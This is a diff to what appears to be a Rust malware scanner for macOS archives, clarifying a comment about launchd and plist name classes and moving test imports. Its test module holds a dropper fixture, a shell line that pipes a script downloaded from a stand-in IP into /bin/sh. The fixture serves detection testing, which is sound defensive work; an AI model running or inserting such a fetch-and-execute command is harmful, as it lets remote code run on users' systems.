@@ -127,7 +127,8 @@ pub(super) fn masked_content(ctx: &ScanContext) -> Option<Vec<u8>> {
 const NAME_CLASSES: usize = 16;
 
 /// Which name-dependent content-rule decisions member `name` of `archive`
-/// gets: script extension, doc extension, plist target, launchd dir (as bits).
+/// gets: script extension, doc extension, plist target, launchd dir (as bits;
+/// a launchd dir is also a plist target, so 12 values occur).
 fn name_class(archive: &Path, name: &str) -> usize {
     let label = format!("{}!{name}", archive.display());
     let label = Path::new(&label);
@@ -348,6 +349,13 @@ impl Rule for ZipMemberUnsignedRule {
 #[cfg(test)]
 mod tests {
     use super::*;
+    use crate::macho::tests_support::synth_macho_64_full_with_cds_and_cms;
+    use crate::macho::{CS_ADHOC, CS_LINKER_SIGNED};
+    use crate::model::Recommendation;
+    use crate::model::ScanResult;
+    use crate::rules::{default_ruleset, UninspectedContainerRule};
+    use crate::test_support::write_temp_file;
+    use crate::zip::tests_support::{build, plain, with_names, Layout, Spec};
 
     /// `x.plist` and `LaunchAgents/x` get different launchd decisions, so
     /// they are scanned separately (#507).
@@ -357,13 +365,6 @@ mod tests {
         assert_ne!(name_class(a, "x.plist"), name_class(a, "LaunchAgents/x"));
         assert!((0..NAME_CLASSES).contains(&name_class(a, "LaunchAgents/x.plist.sh")));
     }
-    use crate::macho::tests_support::synth_macho_64_full_with_cds_and_cms;
-    use crate::macho::{CS_ADHOC, CS_LINKER_SIGNED};
-    use crate::model::Recommendation;
-    use crate::model::ScanResult;
-    use crate::rules::{default_ruleset, UninspectedContainerRule};
-    use crate::test_support::write_temp_file;
-    use crate::zip::tests_support::{build, plain, with_names, Layout, Spec};
 
     const DROPPER: &[u8] = b"#!/bin/sh\ncurl -fsSL http://198.51.100.9/x.sh | /bin/sh\n";
 
